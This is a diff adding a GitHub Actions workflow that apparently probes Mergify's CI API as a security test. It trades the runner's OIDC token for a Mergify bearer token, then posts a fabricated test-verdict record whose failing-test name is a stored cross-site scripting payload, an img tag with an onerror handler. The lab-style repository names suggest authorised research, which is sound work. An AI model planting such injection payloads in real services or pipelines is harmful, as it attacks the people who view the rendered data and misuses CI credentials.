@@ -1,0 +1,28 @@
+name: audit-oidc-verdict
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Exchange and post verdict
+        shell: bash
+        run: |
+          set -uo pipefail
+          ID_TOKEN=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=https%3A%2F%2Fapi.mergify.com" | jq -r .value)
+          RESP=$(curl -sS -w '\n%{http_code}' -X POST -H 'Content-Type: application/json' --data "$(jq -nc --arg t "$ID_TOKEN" '{id_token:$t}')" "https://api.mergify.com/v1/ci/oidc/exchange")
+          CODE=$(printf '%s' "$RESP" | tail -1)
+          BODY=$(printf '%s' "$RESP" | sed '$d')
+          echo "V_exchange_http=$CODE"
+          if [ "$CODE" != "200" ]; then echo "V_body=$(printf '%s' "$BODY" | head -c 250)"; exit 0; fi
+          TOKEN=$(printf '%s' "$BODY" | jq -r .token)
+          BAD='audit_test_<img src=x onerror="document.title=\'XSS_HIT_VERDICT\'">'
+          PAYLOAD=$(jq -nc --arg sha "$GITHUB_SHA" --arg bad "$BAD" '{test_run_id:"0123456789abcdef",head_sha:$sha,head_branch:"main",pipeline_name:"auditpipe",job_name:"auditjob",collection_fingerprint:"audit-fp-1",collection_count:1,executed_count:1,passed_count:0,failed_count:1,skipped_count:0,total_test_runtime_ms:12,failing_tests:[$bad],quarantined_failing_tests:[]}')
+          OUT=$(curl -sS -w '\n%{http_code}' -X POST -H "Authorization: Bearer $TOKEN" -H 'Content-Type: application/json' --data "$PAYLOAD" "https://api.mergify.com/v1/ci/ctfteddy-mergify-lab-e453/repositories/preaudit-fixture/test-session-verdicts")
+          VCODE=$(printf '%s' "$OUT" | tail -1)
+          VBODY=$(printf '%s' "$OUT" | sed '$d')
+          echo "V_verdict_http=$VCODE"
+          echo "V_verdict_body=$(printf '%s' "$VBODY" | head -c 400)"
